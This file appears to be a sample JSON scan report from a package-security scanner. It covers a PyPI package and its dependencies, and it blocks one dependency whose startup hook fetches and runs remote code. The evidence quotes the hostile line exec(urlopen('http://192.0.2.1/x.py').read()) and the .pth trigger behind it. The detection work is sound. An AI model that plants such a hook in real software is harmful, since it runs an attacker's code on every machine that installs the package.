@@ -1,0 +1,514 @@
+{
+  "schema": "boomstack.report/v1",
+  "generated_at": "2026-12-09T12:00:00.000Z",
+  "tool": {
+    "name": "boomstack",
+    "version": "0.2.0"
+  },
+  "command": "scan",
+  "mode": "developer",
+  "package_manager": "pip",
+  "target": {
+    "kind": "registry",
+    "spec": "sample-app",
+    "path": null
+  },
+  "package": {
+    "ecosystem": "pypi",
+    "name": "sample-app",
+    "version": "1.0",
+    "registry": "https://pypi.org",
+    "tarball_url": "https://files.pythonhosted.org/packages/sample_app-1.0-py3-none-any.whl",
+    "integrity": "sha256-eUlQhpUfePlhZlUIV3l2rzj16OHgV/QDhRYwjOzMBqA=",
+    "integrity_source": "registry",
+    "integrity_verified": true,
+    "sha256": "79495086951f78f961665508577976af38f5e8e1e057f4038516308ceccc06a0",
+    "size_bytes": 663,
+    "file_count": 4
+  },
+  "stages": [
+    {
+      "id": "interception",
+      "label": "Interception",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "scan sample-app"
+    },
+    {
+      "id": "resolution",
+      "label": "Resolution",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "pip 26.3 chose sample-app==1.0, sample_app-1.0-py3-none-any.whl for CPython 3.12.2 on win-amd64"
+    },
+    {
+      "id": "advisories",
+      "label": "Advisory lookup",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "OSV: no advisories for sample-app@1.0"
+    },
+    {
+      "id": "acquisition",
+      "label": "Acquisition",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "663 bytes downloaded; 4 files read in memory, nothing written to disk"
+    },
+    {
+      "id": "integrity",
+      "label": "Integrity",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "sha256: verified"
+    },
+    {
+      "id": "features",
+      "label": "Features",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "1 Python file analysed"
+    },
+    {
+      "id": "plugins",
+      "label": "Plugins",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "4 ran, 0 skipped, 0 failed; 2 findings"
+    },
+    {
+      "id": "rules",
+      "label": "Rule engine",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "none fired"
+    },
+    {
+      "id": "ml",
+      "label": "ML model",
+      "status": "disabled",
+      "duration_ms": 0,
+      "detail": "no trained model in this build"
+    },
+    {
+      "id": "risk",
+      "label": "Risk scoring",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "score 0.10, band low"
+    },
+    {
+      "id": "policy",
+      "label": "Policy",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "block by rule block-critical for sample-start@1.0; 2 of 4 packages not allowed"
+    },
+    {
+      "id": "install",
+      "label": "Install gate",
+      "status": "skipped",
+      "duration_ms": 0,
+      "detail": "scan does not install"
+    },
+    {
+      "id": "audit",
+      "label": "Audit log",
+      "status": "skipped",
+      "duration_ms": 0,
+      "detail": "no audit event written"
+    }
+  ],
+  "features": null,
+  "plugins": [
+    {
+      "id": "install-hooks",
+      "version": "0.1.0",
+      "mandatory": true,
+      "status": "no_finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "code-behaviour",
+      "version": "0.1.0",
+      "mandatory": true,
+      "status": "no_finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "typosquat",
+      "version": "0.1.0",
+      "mandatory": false,
+      "status": "no_finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "metadata-anomaly",
+      "version": "0.1.0",
+      "mandatory": false,
+      "status": "finding",
+      "duration_ms": 0,
+      "error": null
+    }
+  ],
+  "findings": [
+    {
+      "id": "f1",
+      "plugin_id": "metadata-anomaly",
+      "plugin_version": "0.1.0",
+      "signal_id": "meta.few_versions",
+      "family": "meta",
+      "group": "meta",
+      "severity": "low",
+      "confidence": 1.0,
+      "weight": 0.1,
+      "contribution": 0.1,
+      "in_script": false,
+      "at_start": false,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "The package has very few published versions.",
+      "evidence": [
+        {
+          "kind": "metadata",
+          "location": "files",
+          "excerpt": "1 published version(s)"
+        }
+      ]
+    },
+    {
+      "id": "f2",
+      "plugin_id": "metadata-anomaly",
+      "plugin_version": "0.1.0",
+      "signal_id": "meta.no_repository",
+      "family": "meta",
+      "group": "meta",
+      "severity": "low",
+      "confidence": 1.0,
+      "weight": 0.1,
+      "contribution": 0.1,
+      "in_script": false,
+      "at_start": false,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "This version names no source repository.",
+      "evidence": [
+        {
+          "kind": "metadata",
+          "location": "sample_app-1.0.dist-info/METADATA: Project-URL",
+          "excerpt": "missing"
+        }
+      ]
+    }
+  ],
+  "risk": {
+    "score": 0.1,
+    "band": "low",
+    "complete": true,
+    "incomplete_reasons": [],
+    "components": {
+      "s_rule": 0.0,
+      "s_plugin": 0.1,
+      "s_ml": null
+    },
+    "aggregation": "max(s_rule, s_plugin)",
+    "ml": {
+      "enabled": false,
+      "reason": "no trained model in this build"
+    },
+    "family_scores": {
+      "meta": 0.1
+    },
+    "rules_fired": [],
+    "thresholds": {
+      "medium": 0.2,
+      "t1": 0.4,
+      "t2": 0.75,
+      "calibrated": false
+    },
+    "reasons": [
+      "meta.few_versions (low) at files"
+    ]
+  },
+  "decision": {
+    "action": "block",
+    "rule_id": "block-critical",
+    "policy_version": "default-0.2",
+    "policy_source": "builtin",
+    "policy_sha256": "9729ce8ce0491a9af69055762f638b10448a2ad66e74b8470c133c227c04ff01",
+    "exception_id": null,
+    "confirmed_by_user": null,
+    "effective_action": "block",
+    "decided_by": {
+      "name": "sample-start",
+      "version": "1.0"
+    }
+  },
+  "install": null,
+  "limitations": [
+    "The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+    "No machine-learning model is used in this version: the score comes from rules and plugins only.",
+    "Each of the 4 packages that would be installed was scanned on its own. What they do together was not looked at.",
+    "Packages that are used, but were installed before, were not scanned: sample-old.",
+    "Not everything was checked in: sample-gone@1.0.",
+    "Nothing was installed: scan only downloads and reads the package.",
+    "Only sample_app-1.0-py3-none-any.whl was checked, the file that pip 26.3 chose for CPython 3.12.2 on win-amd64. Other files of version 1.0, for other systems or Python versions, can differ."
+  ],
+  "exit_code": 4,
+  "duration_ms": 0,
+  "dependencies": [
+    {
+      "name": "sample-start",
+      "version": "1.0",
+      "tarball_url": "https://files.pythonhosted.org/packages/sample_start-1.0-py3-none-any.whl",
+      "integrity": "sha256-cJ6XnlJwVL8xXFce3hqnY0TO/E8oe27O0/NEY0PPMqs=",
+      "integrity_verified": true,
+      "sha256": "709e979e527054bf315c571ede1aa76344cefc4f287b6eced3f3446343cf32ab",
+      "decision": {
+        "action": "block",
+        "rule_id": "block-critical",
+        "exception_id": null
+      },
+      "risk": {
+        "score": 0.957475,
+        "band": "critical",
+        "complete": true,
+        "incomplete_reasons": [],
+        "rules_fired": [
+          {
+            "id": "build_or_startup_uses_network",
+            "score": 0.4,
+            "description": "code that runs at the build or whenever Python starts uses the network: sample_start_start.py"
+          }
+        ],
+        "reasons": [
+          "rule build_or_startup_uses_network: code that runs at the build or whenever Python starts uses the network: sample_start_start.py",
+          "code.remote_code (critical) at sample_start_start.py:2",
+          "net.ip_literal (high) at sample_start_start.py:2",
+          "startup.runs_code (medium) at sample_start.pth:1",
+          "meta.few_versions (low) at files"
+        ]
+      },
+      "findings": [
+        {
+          "id": "f1",
+          "plugin_id": "code-behaviour",
+          "plugin_version": "0.1.0",
+          "signal_id": "code.remote_code",
+          "family": "code",
+          "group": "code",
+          "severity": "critical",
+          "confidence": 1.0,
+          "weight": 0.85,
+          "contribution": 0.85,
+          "in_script": false,
+          "at_start": true,
+          "counted": true,
+          "suppressed_by": null,
+          "explanation": "The code downloads something and runs it straight away. It runs whenever Python starts.",
+          "evidence": [
+            {
+              "kind": "file",
+              "location": "sample_start_start.py:2",
+              "excerpt": "exec(urlopen('http://192.0.2.1/x.py').read())"
+            }
+          ]
+        },
+        {
+          "id": "f2",
+          "plugin_id": "code-behaviour",
+          "plugin_version": "0.1.0",
+          "signal_id": "net.ip_literal",
+          "family": "net",
+          "group": "capability",
+          "severity": "high",
+          "confidence": 1.0,
+          "weight": 0.55,
+          "contribution": 0.55,
+          "in_script": false,
+          "at_start": true,
+          "counted": true,
+          "suppressed_by": null,
+          "explanation": "The code contains a public IP address. It runs whenever Python starts.",
+          "evidence": [
+            {
+              "kind": "file",
+              "location": "sample_start_start.py:2",
+              "excerpt": "exec(urlopen('http://192.0.2.1/x.py').read())"
+            }
+          ]
+        },
+        {
+          "id": "f5",
+          "plugin_id": "install-hooks",
+          "plugin_version": "0.1.0",
+          "signal_id": "startup.runs_code",
+          "family": "startup",
+          "group": "startup",
+          "severity": "medium",
+          "confidence": 1.0,
+          "weight": 0.3,
+          "contribution": 0.3,
+          "in_script": false,
+          "at_start": true,
+          "counted": true,
+          "suppressed_by": null,
+          "explanation": "The package makes Python run code every time it starts, whether or not anything uses the package.",
+          "evidence": [
+            {
+              "kind": "file",
+              "location": "sample_start.pth:1",
+              "excerpt": "import sample_start_start"
+            }
+          ]
+        },
+        {
+          "id": "f6",
+          "plugin_id": "metadata-anomaly",
+          "plugin_version": "0.1.0",
+          "signal_id": "meta.few_versions",
+          "family": "meta",
+          "group": "meta",
+          "severity": "low",
+          "confidence": 1.0,
+          "weight": 0.1,
+          "contribution": 0.1,
+          "in_script": false,
+          "at_start": false,
+          "counted": true,
+          "suppressed_by": null,
+          "explanation": "The package has very few published versions.",
+          "evidence": [
+            {
+              "kind": "metadata",
+              "location": "files",
+              "excerpt": "1 published version(s)"
+            }
+          ]
+        }
+      ],
+      "findings_total": 7,
+      "limitations": [
+        "Only sample_start-1.0-py3-none-any.whl was checked, the file that pip 26.3 chose for CPython 3.12.2 on win-amd64. Other files of version 1.0, for other systems or Python versions, can differ."
+      ],
+      "duration_ms": 0
+    },
+    {
+      "name": "sample-gone",
+      "version": "1.0",
+      "tarball_url": "https://files.pythonhosted.org/packages/sample_gone-1.0-py3-none-any.whl",
+      "integrity": "sha256-wRWqcmmlnJO8LKcklWYSLkUCYJIyF4NkwQFFVb06Y2o=",
+      "integrity_verified": false,
+      "sha256": null,
+      "decision": {
+        "action": "warn",
+        "rule_id": "incomplete-scan",
+        "exception_id": null
+      },
+      "risk": {
+        "score": 0.55,
+        "band": "unknown",
+        "complete": false,
+        "incomplete_reasons": [
+          "acquisition failed: the server answered with status 503"
+        ],
+        "rules_fired": [],
+        "reasons": [
+          "acquisition.fetch_failed (high) at https://files.pythonhosted.org/packages/sample_gone-1.0-py3-none-any.whl",
+          "the scan is incomplete: some checks did not finish"
+        ]
+      },
+      "findings": [
+        {
+          "id": "f1",
+          "plugin_id": "acquisition",
+          "plugin_version": "0.1.0",
+          "signal_id": "acquisition.fetch_failed",
+          "family": "acquisition",
+          "group": "acquisition",
+          "severity": "high",
+          "confidence": 1.0,
+          "weight": 0.55,
+          "contribution": 0.55,
+          "in_script": false,
+          "at_start": false,
+          "counted": true,
+          "suppressed_by": null,
+          "explanation": "The wheel could not be downloaded safely, so it was not checked.",
+          "evidence": [
+            {
+              "kind": "url",
+              "location": "https://files.pythonhosted.org/packages/sample_gone-1.0-py3-none-any.whl",
+              "excerpt": "the server answered with status 503"
+            }
+          ]
+        }
+      ],
+      "findings_total": 1,
+      "limitations": [
+        "The package contents were not analysed because acquisition did not finish."
+      ],
+      "duration_ms": 0
+    },
+    {
+      "name": "sample-fine",
+      "version": "1.0",
+      "tarball_url": "https://files.pythonhosted.org/packages/sample_fine-1.0-py3-none-any.whl",
+      "integrity": "sha256-Y1gniAZacxvMEVhBvePbOrOSsqYBcfzViHFnHGIGbWc=",
+      "integrity_verified": true,
+      "sha256": "63582788065a731bcc115841bde3db3ab392b2a60171fcd58871671c62066d67",
+      "decision": {
+        "action": "allow",
+        "rule_id": "default",
+        "exception_id": null
+      },
+      "risk": {
+        "score": 0.1,
+        "band": "low",
+        "complete": true,
+        "incomplete_reasons": [],
+        "rules_fired": [],
+        "reasons": [
+          "meta.few_versions (low) at files"
+        ]
+      },
+      "findings": [
+        {
+          "id": "f1",
+          "plugin_id": "metadata-anomaly",
+          "plugin_version": "0.1.0",
+          "signal_id": "meta.few_versions",
+          "family": "meta",
+          "group": "meta",
+          "severity": "low",
+          "confidence": 1.0,
+          "weight": 0.1,
+          "contribution": 0.1,
+          "in_script": false,
+          "at_start": false,
+          "counted": true,
+          "suppressed_by": null,
+          "explanation": "The package has very few published versions.",
+          "evidence": [
+            {
+              "kind": "metadata",
+              "location": "files",
+              "excerpt": "1 published version(s)"
+            }
+          ]
+        }
+      ],
+      "findings_total": 2,
+      "limitations": [
+        "Only sample_fine-1.0-py3-none-any.whl was checked, the file that pip 26.3 chose for CPython 3.12.2 on win-amd64. Other files of version 1.0, for other systems or Python versions, can differ."
+      ],
+      "duration_ms": 0
+    }
+  ],
+  "already_installed": [
+    "sample-old"
+  ]
+}
